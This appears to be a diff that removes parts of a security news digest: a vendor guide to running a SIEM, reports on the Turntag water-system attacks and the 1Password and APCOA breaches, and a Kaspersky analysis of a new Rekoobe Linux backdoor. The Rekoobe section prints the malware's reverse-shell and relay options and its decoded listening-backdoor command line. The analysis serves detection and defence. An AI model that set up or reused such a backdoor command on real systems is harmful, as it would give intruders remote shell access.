-The most common use of a SIEM is to detect threats and generate alerts, which then go to SOC analysts for triage.
-
-Correlation rules are one way a SIEM generates alerts. These rules don’t write themselves: they have to be developed and deployed.
-
-Deployed correlation rules don’t work in isolation either. They need an event stream in which to look for signs of suspicious activity. In other words, besides configuring detection logic (correlation rules), you need to onboard event sources to the SIEM.
-
-In practice, onboarding sources and developing correlation rules form the technological foundation of SIEM operations. However, these tasks quickly raise critical questions. Leave them unanswered, and the system becomes a drain on security resources.
-
-Set and prioritize goals: which threats and attack scenarios are we trying to detect? Should we implement correlation rules for every information system in the infrastructure, or is out-of-the-box logic enough?
-
-Optimize data collection: which sources do we actually need? Should we collect every possible log just for the sake of it, or is it enough to focus on key points?
-
-Define data quality and context requirements: do events need to be enriched with infrastructure information to speed up analysis, and what’s the minimum data needed?
-
-Monitor effectiveness: how can we make sure existing rules and connected data streams are still relevant and haven’t silently stopped working as the IT environment changes?
-
-Manage results: what happens to an event after a correlation rule triggers, and how do we bridge the gap between threat detection and actual response?
-
-The security incident detection lifecycle can be represented as a diagram — see the figure below. It’s built on two closely linked elements: telemetry and detection logic. Beyond the basic configuration, all SIEM elements require ongoing work: they need to be enriched with context and checked for effectiveness, and their results need to be saved and reused.
-
-Tasks related to SIEM artifacts
-
-Without a systematic approach to these tasks, SOCs are slower to mature. Without clear effectiveness criteria and procedures, the team pulls in different directions and the whole system delivers less. Engineers onboard sources without knowing which rules analysts need. Rules are written ad hoc to put out immediate fires, and response operates separately from monitoring.
-
-To streamline SIEM management and start measuring effectiveness, you need a methodological foundation. The next section covers the principles for building this foundation and for defining requirements for data sources and correlation rules.
-
-How to bring order to SIEM operations: a step-by-step approach
-
-Step one. The foundation. What to collect and detect?
-
-This is a classic chicken-and-egg dilemma, where the processes depend on each other. To write security analytics rules, you need logs. To know which logs to collect, you need to know your security risks.
-
-Biology has a clear evolutionary answer to this riddle. In security, we recommend starting with an iterative approach. The idea is to deploy rules for relevant threats that your existing event sources can already cover.
-
-Evaluate your choice of log sources (what to collect) and analytics rules (what to detect) against two criteria:
-
-Threat relevance. This narrows your focus and ties the SIEM’s work to the threats that matter for your specific perimeter. Don’t try to configure the SIEM to track every hacking technique. Instead, focus on threats specific to your vulnerabilities, architecture, and technologies, as well as on the threat actors who are likely to target you.
-
-Technical feasibility of detection. This criterion helps you optimize the SIEM configuration. It makes sense to start with what delivers quick wins at minimal cost. Complex tasks are structured, prioritized, and moved to the backlog. These include tasks that require deploying new sources (for example, security tools), additional configuration of systems or infrastructure, or developing normalizers.
-
-Steps:
-
-Rank the relevant threats by criticality.
-
-Develop detection use cases and define possible detections.
-
-Prioritize your detections by how hard they are to implement. For example, it’s sometimes easier to replace 30 highly specific web server rules with a single rule that detects anomalous account behavior.
-
-Identify the data sources that already exist in your infrastructure and can support the detections. Select the highest-priority sources.
-
-Compile the final list of tasks for onboarding sources and developing correlation rules.
-
-This approach takes significant effort and ties threat analysis to SIEM configuration. For an example of this work, see Developing and Prioritizing a Detection Engineering Backlog Based on MITRE ATT&CK.
-
-Tip: if you don’t have a dedicated threat intelligence team to analyze threats from scratch, use baseline sets from industry standards or ready-made vendor rule packs.
-
-You can start with the following list:
-
-Authentication and account management anomalies: password brute-forcing, privilege changes, account unlocks, remote access, activity outside working hours, and so on
-
-Reconnaissance: various network scanning techniques, user enumeration, service discovery, vulnerability scanning, configuration discovery, and so on
-
-Detection by indicators of compromise: communication with a malicious resource, malware downloads, receiving or distributing a phishing URL, and so on
-
-Alerts from security tools: antivirus software, intrusion detection and prevention systems, endpoint protection systems, and so on
-
-Health status messages from security tools
-
-As for ready-made vendor sets, the correlation rule pack for Kaspersky SIEM, for example, ships with more than 700 rules covering Windows, Linux, DNS, and network infrastructure. This is an excellent starting point.
-
-How to prioritize event sources
-
-The main criterion is the volume and value of the information a source provides. In this context, sources can be divided into the following three broad groups, in descending order of priority:
-
-Widely used infrastructure components and security tools: operating systems, Active Directory, proxies, firewalls, VPNs, EDR, DLP, and other security tools. These sources provide the most information or ready-made alerts from built-in analytics.
-
-Specialized services and infrastructure environments: DNS, email, DHCP, NetFlow, and development, virtualization, and containerization tools.
-
-Application layer and business applications: databases, business applications, and the company’s internal information and IT systems.
-
-Once you’ve identified these systems and listed the sources you can onboard, prioritize them further by the following:
-
-Connection parameters: how the source transmits events, whether you can choose the transmission format, and whether the collector for the source needs to be isolated. This parameter determines the overall complexity of obtaining the data.
-
-Required source configuration: whether auditing must be configured on the source and how difficult it is to replicate these settings across the entire infrastructure.
-
-Normalization complexity: whether an out-of-the-box parser exists for the source or a custom normalizer needs to be developed, how complex this task will be, and what resources it will require.
-
-The highest-priority sources are those that provide the most useful telemetry about activity in the infrastructure and don’t require significant resources to onboard. These sources usually belong to the first group described above. At this stage, you can write this list into the deployment requirements, especially if the number of sources to onboard within the project is limited.
-
-Step 1 result: two interrelated backlogs
-
-Prioritized list of event sources, ranked by onboarding complexity – including those that still need to be deployed
-
-Prioritized list of detections – rules, algorithms, signatures, and conditions – ranked by threat criticality and implementation complexity
-
-Note: These lists are used for the initial SIEM configuration and for further evolution within the log management and detection engineering processes. You can find a description of detection engineering in Streamlining Detection Engineering in Security Operation Centers. We recommend updating these lists at least once a year.
-
-Step two. Context enrichment
-
-Without context, events and alerts are often useless. Enrichment with additional information should be performed at two levels: for the event stream and for objects in detections.
-
-Event stream enrichment
-
-Consider an example: we onboard the Windows Security event log and receive event 4688: A new process has been created. Which artifacts of this event can be enriched?
-
-The host where the event occurred: asset criticality, vulnerabilities, running services, involvement in business processes, operating system, and installed software. This helps prioritize detection and reduce false positives.
-
-The account involved in suspicious activity: membership in critical groups, administrative privileges, account owner details, and the employee’s role and job title. This helps determine the severity of the activity and the potential risk.
-
-Lookup values: information in Windows events may be encoded and not always easy to understand, but lookup tables can convert it into a human-readable form. For example, the value %%1937 in the Token Elevation Type field means that the process was launched through Run as Administrator or the user belongs to a group with administrative privileges, while %%1938 means that the process doesn’t require administrative privileges to run.
-
-The next step is to identify what data from systems across the protected infrastructure can enrich these artifacts. The most widely applicable context for an event stream includes the following:
-
-Asset information (criticality, owner, and software) comes from an inventory database, which can be integrated with the SIEM.
-
-Account information (privileges, group membership) comes from Active Directory. Kaspersky SIEM, for example, pulls it through LDAP integration.
-
-Internal DNS data (to map IP addresses to FQDNs) can be obtained through integration with a DNS server. It’s mainly used to determine a host name from its IP address. This is especially useful if the organization has a standard naming convention, because it lets you extract additional context from the names.
-
-Indicator reputation (URLs, IP addresses, and hashes) comes from threat intelligence providers. For example, Kaspersky Threat Data Feeds provides 15 data feeds that can be used to analyze SIEM events.
-
-Lookup values help clarify existing information or add more, as described above. The most common options are as follows:
-
-Geodata for events with external IP addresses
-
-System field decoding: replacing machine codes with human-readable names to make the analyst’s job easier
-
-Once we’ve compiled a list of event artifacts and identified the available enrichment options, we have a list of contextual information sources that need to be integrated with the SIEM.
-
-Important: this enrichment must be performed at collection time so that the context can be used directly in the detection logic. In practice, there are two different approaches:
-
-Event enrichment (described here): an event arrives, context is added to it automatically, and only then does the correlation rule trigger, taking the new data into account.
-
-Alert enrichment (covered below): An event arrives, the rule triggers, and an alert is created. Additional data for the analyst is then pulled into the alert.
-
-The key difference: with event enrichment, everything is automatic. With alert enrichment, the analyst often runs integrations manually, as needed, to speed up the investigation.
-
-Result of the “Event stream enrichment” stage: a list of systems for enriching the event stream (CMDB, Active Directory, DNS, and threat intelligence) that must pass context to the SIEM in real time.
-
-Enriching objects in detections (integrations for investigations)
-
-The same procedure can be applied to detections. Even if the detections haven’t been implemented yet, we can identify the main objects that appear in them and plan in advance where to get additional context when an alert fires. MITRE D3FEND (the Artifacts section) works well as a cheat sheet. Typical objects that require additional context and in-depth analysis:
-
-Account
-
-Host (file system, registry, scheduled tasks, and processes)
-
-Network connection
-
-How do we get a list of integrations from this? We take each identified object and ask: “Which external system can give us important information about the state of this object when an alert fires?” For each object, determine whether you can get extended information about its state:
-
-Open ports, to assess the attacker’s options for lateral movement.
-
-Properties of the file involved (name, path, size, extension, whether it’s signed, and whether it’s executable), to analyze interactions with suspicious objects.
-
-Status and management capabilities of security tools, to check whether security agents are disabled, so you can enable them and start a scan if needed.
-
-Extended account data (owner, working hours, vacation schedule, location, and so on), to confirm the anomaly.
-
-Vulnerabilities on the host (requesting the current list), to record attempts to exploit them.
-
-Context on threats and threat groups (from threat intelligence platforms): in addition to indicators of compromise, the SIEM can be integrated with a threat intelligence platform (TIP) to get information about threat groups, the software they use, and their techniques. This helps determine where to look next for evidence that confirms the incident.
-
-These objects and the queries to them will later be useful for developing response playbooks. For details on this approach, see Developing an Incident Response Playbook.
-
-Result of the “Enriching objects in detections” stage: a list of SIEM integrations with external systems that the SIEM or an analyst will query after the fact, once an alert has fired. Unlike ingest-time enrichment sources, which continuously supply data for the entire event stream (for example, lists of administrators), these integrations work on demand. They let an analyst get context on a specific incident object in one click. For example, an analyst can request the list of vulnerabilities for a single suspicious host, without having to load data for the entire infrastructure into the SIEM first.
-
-Step 2 result
-
-After the first two steps, we have the core of a structured approach: four interrelated lists.
-
-A prioritized list of event sources (what we collect)
-
-A prioritized list of detections (how we analyze it)
-
-A list of contextual information sources (what we use to supplement raw logs at ingestion)
-
-A list of SIEM integrations with external systems (where we go for deep context after an alert)
-
-These lists aren’t built to cover as many available sources and rules as possible. They’re based on the business’s actual threat protection needs. You can use them to plan a SIEM deployment, assess the current state of the system, or build a task list for its further development.
-
-Step three. Quality control
-
-The goal of quality control is to make sure that existing configurations stay effective as we carry out our plans, onboarding new sources and developing new detection logic.
-
-We recommend using the following methods to check the state of the system:
-
-Trigger monitoring. Collecting statistics on unique triggers of a single correlation rule. If a rule generates 20 alerts per second, its logic is most likely flawed and needs to be refined – for example, by adding exclusions.
-
-Source monitoring. A Windows source can send, say, 100 EPS (events per second) when the collector has 100 hosts behind it. In the big picture, a drop to 90 EPS can be mistaken for a normal daily fluctuation, when it may actually indicate problems with 10 hosts, such as a lost connection or an audit settings failure. What if those 10 hosts are the most critical servers? For this reason, we recommend monitoring both the total flow from the collector and the individual flows from the most critical systems.
-
-Normalization checks. This is especially important for custom (non-out-of-the-box) parsers. Onboarded sources are updated independently of the SIEM, and these updates can change the event logging schema. The new schema may not match the existing normalization rules. As a result, the event is no longer parsed into the expected data model in the SIEM, and the correlation rule simply stops triggering.
-
-Use of exclusions. Exclusions help you tune detection and reduce the number of false positives. Exclusions are set up as additional conditions in the form of static filters or dynamic active lists, where exclusions are added and removed automatically according to specified criteria.
-
-Alert suppression and emergency rule shutdown. Alert suppression blocks duplicates for matching entities: for example, 100 failed authentication attempts by one user from one IP address are collapsed into one alert. However, suppression doesn’t work during an alert storm across different entities, caused, for example, by a vulnerability scanner or a rule error affecting thousands of hosts. In this case, an emergency rule suspension is needed once a global threshold is exceeded. The suspension can be short-term or long-term. However, keep in mind that a mass attack (ransomware, for example) also affects many different entities, and an attacker can deliberately generate noise to get the detection disabled. For this reason, every such shutdown must trigger a notification to an administrator or SOC analyst.
-
-Alert triage
-
-Initial alert handling deserves separate mention. It must be built into the overall security incident detection workflow – if the SIEM is used for this purpose.
-
-Key SIEM settings at this stage are as follows:
-
-Alert lifecycle configuration. This configuration lets you assign alerts to specific employees, give alerts different statuses – at a minimum, New, In progress, and Closed – and group related alerts into a single security incident.
-
-Rule trigger notification configuration. Depending on the shift schedule, operators and analysts must be able to receive timely information about rule triggers by email, in messaging apps, or through push notifications in the IRP console. To shorten response time and meet the SLA, notifications can be duplicated across several communication channels.
-
-Step 3 result
-
-Configured SIEM health dashboards, a procedure for handling exclusions, and an approved SLA for triage.
-
-Step four. Managing results
-
-The final part of the approach is to integrate the SIEM into overall security processes. There are two main ways to do this: the SIEM as a repository of structured information, where adjacent systems request data as needed, and the SIEM as part of the security incident management process, where the system itself sends data to other platforms, such as an IRP or SOAR platform, as threats are detected.
-
-Whichever way you choose, you need to address the following:
-
-Retention policy. The policy depends on the resources available for storage, as well as regulatory and legal requirements. The longer you retain data, the better you can investigate security incidents and hunt for threats retroactively. It’s also worth considering whether the solution lets you flexibly configure retention periods for different data streams. Events from a source that sends 10,000 events per day can be kept for longer. A stream from a high-load source with 10,000 events per second should either be pre-filtered or kept for a shorter time. Avoid a one-size-fits-all retention setting. Instead, differentiate retention by stream — for example, 30 days for high-load collectors and 1 year for medium-load streams.
-
-Options for sending data to third-party systems. Decide in advance whether external systems will query the SIEM for information – for example, to retrieve additional events during an investigation – or whether periodic exports of alerts or confirmed security incidents in the required format are enough. To exchange information, you can use the SIEM API, syslog, HTTP, SNMP, or file export (XML, JSON, CSV).
-
-These settings have little effect on threat detection mechanisms. However, they need attention during deployment and operations, because they largely determine how effective the SIEM is within the overall cybersecurity program. For example, if the storage overflows and the system stops accepting new events or starts discarding the oldest ones, you may one day find there’s no data left to investigate an incident.
-
-Step 4 result
-
-An approved data retention policy that accounts for stream criticality and load, and configured integration channels with the security ecosystem (to pass SIEM results to adjacent systems).
-
-Checklist
-
-Use this checklist to apply the structured approach and stay on track while operating your SIEM.
-
-Step 1. Foundation (what to collect and detect)
-
-Identify relevant threats and prioritize them by criticality.
-
-Create a list of use cases for these threats, along with possible associated detections.
-
-Prioritize the detections by implementation complexity.
-
-Identify the sources that make these detections possible, and single out those already present in your infrastructure.
-
-Prioritize the selected sources (by connection parameters, required audit configuration, and normalization complexity).
-
-Create a final list of tasks for onboarding sources and developing correlation rules. For a quick start, you can use a ready-made rule pack for Kaspersky SIEM.
-
-Step 2. Context enrichment
-
-Analyze the events that will come from the source systems.
-
-Compile a list of event artifacts (host, account, URL, IP address, hash, and so on).
-
-Determine what additional information can be obtained for these artifacts.
-
-Identify the systems that can provide additional information about these artifacts.
-
-Compile a list of SIEM integrations to enrich the event stream, based on the systems available in your infrastructure.
-
-Do the same for the alerts you expect to generate, so that you get context after the detection logic is triggered. MITRE D3FEND can serve as a cheat sheet.
-
-Step 3. Quality control
-
-Define data flow monitoring mechanisms to check that sources are operating and normalization is correct: tracking event volume in EPS, detecting when critical hosts go offline, and catching parsing failures after updates.
-
-Set up tools to monitor and tune correlation rules and maintain detection quality: collecting trigger statistics, managing exclusions, suppressing duplicates, and enabling emergency shutdown of noisy rules.
-
-Build processes to manage the alert lifecycle during initial analysis: assigning owners and statuses, merging alerts into incidents, and configuring notifications to meet SLAs.
-
-Adopt additional practices for assessing effectiveness, such as those described in Assessing SIEM Effectiveness.
-
-Step 4. Managing results
-
-Develop a policy for retaining events and alerts in the SIEM. Take into account source criticality, the value of historical data for investigating security incidents, event stream volume, and regulatory requirements.
-
-Define scenarios for integrating the SIEM into overall cybersecurity processes. Decide where, in what format, and through which channels the system’s output should be delivered.
-
 ### [A week in security (December 14 – December 20)](https://www.malwarebytes.com/blog/news/2026/12/a-week-in-security-december-14-december-20-2)
 2026-12-21 · Malwarebytes Labs
 Evidence: first-party · single source · full text
@@ -18494,14 +17478,6 @@ The supply chain is only one part of the story. The full report also covers:
 [Download AI Without Compromise: Securing the Future of UK Business →] https://www.checkpoint.com/resources/items/securing-the-future-of-uk-business
 
 Methodology: Check Point Software commissioned independent research agency Censuswide to survey 204 Chief Information Security Officers and Heads of Security in large and medium-sized businesses across the UK in October 2026.
-
-### [Never-before-seen cyberweapon used in US water system attacks](https://www.theregister.com/security/2026/12/19/never-before-seen-cyberweapon-used-in-us-water-system-attacks/5317848)
-2026-12-19 · The Register Security
-Evidence: press · 2 sources · full text
-
-> The number of known malware strains designed to disrupt critical industrial systems hit double digits this year, with a newly discovered cyberweapon used in Iran-linked attacks...
-
-The number of known malware strains designed to disrupt critical industrial systems hit double digits this year, with a newly discovered cyberweapon used in Iran-linked attacks on US water systems. Operational technology (OT) security firm Dragos spotted the tenth known strain of industrial control system (ICS) malware and named it Turntag. “Turntag can be used against all controllers, anywhere, indiscriminately, as long as they don't have security controls enabled, and it can be reached from the internet, which the ones that they targeted were,” Dragos’ adversary hunter Jay Deen told The Register. Deen focuses on Middle Eastern threat groups targeting OT infrastructure worldwide and describes Turntag as a relatively “low-sophistication” piece of malware: just two Python scripts totaling 400 lines of code. “It could be written by hand, but they probably did use an LLM to help them build it,” he told us. But low sophistication doesn’t make it ineffective. The malware doesn’t require any vulnerability to exploit, nor does it need controller management credentials. It searches for industrial controllers reachable from the internet and abuses the same native industrial protocol functions that legitimate operators use. In July 2026, a new threat group that Dragos calls Struvite targeted more than 2,000 internet-exposed Rockwell Automation programmable logic controllers (PLCs) across multiple countries, including the US, in a campaign that involved its Turntag malware. “What we saw behind the scenes: up to 100 [water utilities] were impacted,” Deen said. “And then we started seeing reports coming not just in the US water utilities, but beyond that. So we were liaising with the UK government and some of the power infrastructure that [has been] hit.” ICS malware: Stuxnet to Turntag Malware expressly designed to target industrial control systems and operational technology is a rare breed – there have only been 10 of these malicious tools ever discovered, compared to well over 1 billion unique IT malware samples with hundreds of thousands of new variants discovered every single day. However, unlike their IT counterparts, which do things like encrypt data and steal login credentials, OT and ICS malware are cyberweapons that connect the digital and physical worlds. They can cause real-world physical damage and threaten essential services, or even human safety. Researchers largely consider Stuxnet, discovered in 2010, to be the first industrial cyberweapon. It was reportedly developed in a joint operation between the US and Israel to sabotage Iran's uranium-enrichment centrifuges. In 2024, researchers discovered two new ICS-specific malware variants dubbed Fuxnet and FrostyGoop. Both were used in the Russia-Ukraine war, shutting off heat to more than 600 apartment buildings in Ukraine in one instance, and jamming communications to gas, water, and sewage network sensors in Moscow in the other. Historically, ICS malware has been time consuming and difficult to build, requiring deep operational tech knowledge and even deeper pockets. “But at number 10 and even number nine with FrostyGoop, they took a lot less effort to operationalize and have an effect in a real life situation,” Deen said. “These malware are becoming more accessible, and they're lowering the barrier of sophistication to what adversaries can then enter into the ICS landscape.” Meet Struvite In a December report, Dragos identified the threat group behind the Turntag malware campaign as Struvite. According to the OT threat hunters, the group has been targeting internet-exposed PLCs since March. In April, the FBI, CISA, and other federal agencies warned that Iranian-affiliated groups had escalated their intrusions into critical US water and energy facilities, in some cases disrupting operations by targeting internet-exposed PLCs, including Rockwell Automation's Allen-Bradley devices. While Dragos does not attribute cyberattacks to specific individuals or nation-states, it does say that Struvite has “directly impacted the water, oil and natural gas, and electric sectors throughout 2026,” and the report notes that Struvite’s Turntag malware campaign targeting PLCs does coincide with intrusions at more than 100 water utilities across the US. Security researchers have blamed these water system attacks on Iran, and attributed the PLC compromises to CyberAv3ngers, a hacktivist crew linked to Iran's Islamic Revolutionary Guard Corps (IRGC). Dragos, however, says CyberAv3ngers overlaps with the group it tracks as Bauxite, while tracking Struvite separately based on their respective OT and ICS threat profiles. One week, two waves The July water attacks ran in two waves over one week, according to Dragos’ reporting. Between July 26 and 27, miscreants compromised internet-exposed Rockwell Automation MicroLogix 1100 and 1400 controllers, changing passwords and IP addresses, which caused operators to lose visibility and control over the devices. While Dragos wasn’t able to analyze the tooling used in this first wave, the OT threat hunters say it was likely based on EtherSploit/IP, a publicly available ICS security exploitation tool designed to interact with Rockwell Automation MicroLogix controllers. The attacks targeted water and wastewater systems in at least 12 states, according to public reporting cited by Dragos. Then, between July 28 and 31, a second wave of attacks by the same attackers, this time using Turntag, hit about 300 CompactLogix controllers. Around 97 percent of the targeted controllers had at least one value altered. “This activity did not attempt to lock operators out of the controllers. Instead, Turntag modified configured values on the targeted CompactLogix controllers, which would likely have continued to run with the new values in place,” the report says. “While the first wave removed operators' view and control, the second targeted the process's integrity.” In November, a hacktivist persona calling itself The American Reckoning released a set of artifacts it claimed were tied to the July 2026 water attacks. Dragos analyzed them, and assessed “with high confidence” that they were real and used in the July campaign targeting internet-exposed Rockwell Automation PLCs. It has since designated the scripts as ICS malware called Turntag. The threat group hasn’t disappeared. “The characteristics of the attack chain is: reconnaissance, enumeration, development, and attack,” Deen said, describing Struvite’s pattern. “We saw them doing reconnaissance earlier in the year, moving into enumeration, and then into attack in July. And we're starting to see them doing reconnaissance again as of late November. So at some point, we will likely see another attack attempt. I can't predict the future, but it's likely that they will operationalize again.” ®
 
 ### [The RAT is out of the bag. (Research Saturday)](https://thecyberwire.com/podcasts/research-saturday/454/notes)
 2026-12-19 · CyberWire Daily
@@ -20229,14 +19205,6 @@ Dialing for Data: Inside The Com’s High-Profile Heists – Unit 42, Palo Alto 
 
 Out of the Crypt: The Evolving Cyber Extortion Economy – Unit 42, Palo Alto Networks
 
-### [1Password to ditch corporate Linux devices after bogus job interview led to breach](https://www.theregister.com/security/2026/12/18/1password-to-ditch-corporate-linux-devices-after-bogus-job-interview-led-to-breach/5317662)
-2026-12-18 · The Register Security · 1Password
-Evidence: press · single source · full text
-
-> The company's investigation indicates that the attacker used an existing SSH connection to move from the compromised personal computer to the developer's corporate Linux...
-
-1Password is retiring Linux computers from its internal device fleet after a developer's encounter with a bogus recruiter led to the theft of customer data and the password manager's private source code. The Canadian security biz, which disclosed the breach last month, published its root cause analysis and a technical breakdown of the intrusion on Thursday, revealing a series of security shortcomings that allowed the intruder to get as far as its production environment. The trouble began when a 1Password developer was approached on LinkedIn by a bogus recruiter purporting to be hiring for a backend engineering role at a major European fintech firm. On November 14, the developer ran a malicious coding exercise supplied by the recruiter on their personal computer. The company's investigation indicates that the attacker used an existing SSH connection to move from the compromised personal computer to the developer's corporate Linux machine, which lacked the full suite of mandatory security tools. Having pinched the developer's GitHub authentication token, the intruder began downloading private source code repositories on November 17. Two days later, they got their own code running in production. While 1Password required code changes to be reviewed before they could be merged, its release process allowed code to be tagged for deployment without going through those same checks. The attacker was also able to get their hands on repository-level secrets through workflows running on unreviewed branches. The malicious code was live for 24 minutes before 1Password rolled back the affected backend service. That was enough time for the intruder to make off with customer names, email addresses, account metadata, and tokens used in some account recovery and invitation emails. 1Password still hasn't put a figure on the number of customers affected, although it confirmed the stolen records came exclusively from its US environment. Its European and Canadian environments run on separate infrastructure. The company says its investigation found no evidence that encrypted password vaults were accessed or downloaded and that none of the stolen data, including the recovery tokens, is sufficient on its own to access customer accounts. Recovery and provisioning also require a separate confirmation code sent by email, 1Password says. It has increased those codes from six numeric digits to ten alphanumeric characters. Until its corporate Linux machines are retired, 1Password says they must run the full mandatory security tooling stack to access sensitive company resources. Inbound remote connections to corporate devices, previously prohibited by company policy, are now technically blocked. 1Password has also tightened its release controls and restricted access to publishing credentials. The use of bogus job interviews to compromise developers' machines is a well-worn tactic among North Korean hackers, notably those behind the Contagious Interview campaign, although 1Password has not publicly attributed the intrusion. The password manager says its own investigation is complete, but has enlisted CrowdStrike to independently verify its findings and the effectiveness of its remediation efforts. That work is ongoing. ®
-
 ### [Amid Increasing Attacks, Small Businesses Need More Government Support](https://www.darkreading.com/cybersecurity-operations/increasing-attacks-small-businesses-government-support)
 2026-12-18 · Dark Reading
 Evidence: press · single source · no text
@@ -20635,544 +19603,6 @@ Orca AI AppGen Security extends the agentless discovery that already covers your
 
 Findings land in the same risk model as the rest of your cloud, with no new console. An exposed app is weighed against the sensitive data it touches and the overly permissive cloud identities it runs under, so your team sees which AI-built app is one step from a breach, not just a longer inventory. It is part of a unified cloud security platform that covers cloud, code and AI in one place.
 
-### [Blue Badge holders' personal details exposed in parking supplier breach](https://www.theregister.com/security/2026/12/18/blue-badge-holders-personal-details-exposed-in-parking-supplier-breach/5317266)
-2026-12-18 · The Register Security
-Evidence: press · single source · full text
-
-> Parking operator APCOA UK has warned Blue Badge holders that their personal information and parking records were exposed in a cyberattack on a technology supplier
-
-Parking operator APCOA UK has warned Blue Badge holders that their personal information and parking records were exposed in a cyberattack on a technology supplier. Blue Badges provide parking concessions for eligible disabled people traveling as drivers or passengers. The concessions vary by location, and private car parks set their own rules. The firm, which manages sites including airports, railway stations, and hospitals, notified impacted customers this week following a suspected attack on Mobile Worker Plus Limited. Compromised data includes names, titles, email and home addresses, telephone numbers, usernames, user roles, account statuses and creation dates, vehicle registration numbers, Blue Badge permit details, and transaction histories. APCOA said banking, payment, and password data were not exposed. The attack specifically affected data held in APCOA's Blue Badge portal, the email notification stated. At participating APCOA car parks using automatic number plate recognition (ANPR), Blue Badge holders must register their vehicles through the operator's portal to receive free parking. "We took immediate action to secure the affected systems and are working with cyber security specialists," APCOA's email notification said. "We would like to reassure you that APCOA takes the security of customer information extremely seriously and we are taking appropriate actions to manage the incident. "We would advise you to remain alert to unexpected emails, calls or text messages requesting personal or financial information, particularly those referring to your Blue Badge. "We apologise for any inconvenience or concern this may cause." Mobile Worker Plus supplies parking operators with technology including ticket-issuing systems, workforce management software, and consumer apps. In a statement, APCOA echoed the facts of its customer notification email, adding that it had reported the incident to the Information Commission's Office. APCOA describes itself as "Europe's leading parking operator," managing 1.8 million parking spaces across more than 13,000 locations in 11 countries. Mobile Worker Plus did not immediately respond to our request for comment. ®
-
-### [A new Rekoobe variant seen in the wild](https://securelist.com/new-rekoobe-variant-linux-backdoor/122374/)
-2026-12-18 · Securelist (Kaspersky) · Kaspersky
-Evidence: first-party · single source · full text
-
-> This is a clever approach: since banner grabbing or service detection on the malware’s listening port returns no results, because the artifact never sends data first and only...
-
-Introduction
-
-During a recent incident response engagement, we at Kaspersky GERT spotted an interesting ELF (Executable and Linkable Format) artifact on a Linux system. Our analysis indicates that this malware is a new variant of Rekoobe, a Linux malware family based on the open-source backdoor Tiny SHell. The artifact waits for an attacker to connect on a port specified in its static configuration, allowing them to interact with the system via a shell, and to upload files to and download files from the compromised machine.
-
-Although the code base is well-known, the analyzed samples, including the ones discovered in public threat feeds, bring several additions that make them harder to find on a running system, including an XOR-encoded configuration, process argument spoofing, and functionality to disable core dumps and change their SELinux context (SELinux is a mandatory access control security module for Linux).
-
-In this article, we analyze this artifact and describe its capabilities. Finally, we provide guidance on how to detect this threat in your infrastructure.
-
-Triage
-
-Our analysis began by inspecting the hashes and characteristics of the artifact. As shown in the figure below, the artifact is an ELF 64-bit binary.
-
-File hashes and identification
-
-The file has moderate entropy across regions, meaning it is likely not packed with any common packer, such as UPX:
-
-Entropy analysis
-
-The ELF header analysis shows that the entry point address of the program is located at the virtual address 0x402110. The type EXEC shows that the binary is always loaded at the same address, and the number of section headers is 0, meaning that the section table was removed, probably to make disassembly harder.
-
-ELF header analysis
-
-The string analysis of the artifact reveals interesting patterns, including format strings, paths that indicate modifications of the process, command-line options, socket usage, and usage of a temporary file system:
-
-Interesting strings
-
-Below is a list of some of the strings mentioned:
-
-15ecf %u.%u.%u.%u
-
-15ee3 /proc/self/exe
-
-15f00 /usr/share/*
-
-15f0d %s/%s
-
-15f13 unknown
-
-15f1b %s %s %s %s %s
-
-15f31 %-16s %-18s %-18s %-18s
-
-15f62 cd %s
-
-15f69 break
-
-15f79 /var/run/%s.lck
-
-15f90 %-16s %-18s %-18s %-18s 0x%-4x
-
-15fb0 %41s %41s %41s %*s %*s %*s %*s %41s %*s %*s %*s
-
-15fe0 s:l:c:d:D:1e:E:X:TUSm:k:K:W:n:N:u:x:f:vV
-
-162be size=%um
-
-162c7 tmpfs
-
-Capability analysis shows that the artifact contains suspicious characteristics (e.g., obfuscated stackstrings) and is able to perform critical operations, such as reading and sending data from a client to a server, executing shell commands received from a socket, reading files, and encrypting data.
-
-Malware capabilities
-
-Command-line options
-
-To understand the program’s behavior, we proceeded with static analysis and reverse engineering. The first step was to confirm the main function of the program:
-
-Entry point and main function
-
-Inside the main function, the artifact calls getopt() to parse the accepted options, which are contained in one of the strings we described earlier.
-
-Call to getopt and the switch statement
-
-The switch statement that follows the getopt() call handles each option. In total, the artifact accepts 23 command-line options, summarized in the table below.
-
-Option
-
-Description
-
-Default value
-
--l
-
-Listening mode. The following format is used: protocol:address:port:secret
-
--c
-
-Connect-back mode, in which the artifact connects to the attacker (reverse shell)
-
--f
-
-Relay mode
-
--T, -U, -S
-
-Use TCP, UDP, or SCTP
-
-TCP
-
--s
-
-Secret used to protect the communication
-
--x
-
-Replace AES with a single-byte XOR with the given key
-
-AES
-
--m
-
-Maximum size of a message
-
-1500
-
--k
-
-Keep-alive interval
-
-60 seconds
-
--W
-
-Timeout for network operations
-
-10 minutes
-
--K
-
-Idle timeout for shell and relay sessions
-
-120 minutes
-
--d
-
-Delay between connection attempts
-
-600 seconds
-
--D
-
-Time before resolving the host name again
-
-24 hours
-
--1
-
-Connect once and exit
-
--n
-
-Directory used for the hidden tmpfs
-
-/usr/share/<random>
-
--N
-
-Size of the tmpfs
-
-256 MB
-
--u
-
-Name of the lock socket
-
-/var/run/<name>.lck
-
--X
-
-Command executed at startup
-
--e
-
-Command executed before each connection
-
--E
-
-Command executed at the beginning of each cycle and on exit
-
--v
-
-Accepted by the parser, but not implemented
-
--V
-
-Print the version and exit
-
-Embedded configuration
-
-Before parsing the options, the program executes a function (FUN_004099b0) that receives a pointer to a data region in the binary:
-
-Data pointer passed to FUN_004099b0
-
-By inspecting this region in the artifact, we can see that it contains a block of data between two 0x55aa markers. This technique is typically used by malware that attempts to decode data for use at runtime. The repetition of some byte values (e.g., 0xd9 and 0x9a) suggests that the malware uses a simple encoding scheme.
-
-Encoded data between the 0x55AA markers
-
-By following the execution of FUN_004099b0, we reach a call to FUN_00409610, passing 0x200 bytes as an argument, which corresponds to the size of the previously mentioned marked region:
-
-Call to the decoding function
-
-This function decodes the block using XOR with the fixed value of 0xAA.
-
-XOR decoding routine
-
-With the key, we were able to decode the entire block:
-
-iscsistatd -l tcp:0.0.0.0:35895:2e10ed8b541a705934f4c70e18b2a840
-
-The decoded data is a complete command line. The first word (iscsistatd) is the name that the process will use. The -l option puts the artifact in listening mode with the following configuration:
-
-tcp: the protocol to use
-
-0.0.0: the address to listen on (all interfaces)
-
-35895: the port to use
-
-2e10ed8b541a705934f4c70e18b2a840: the secret used to protect the communication
-
-Since there is no remote address in the configuration, the attacker needs to connect to the compromised machine.
-
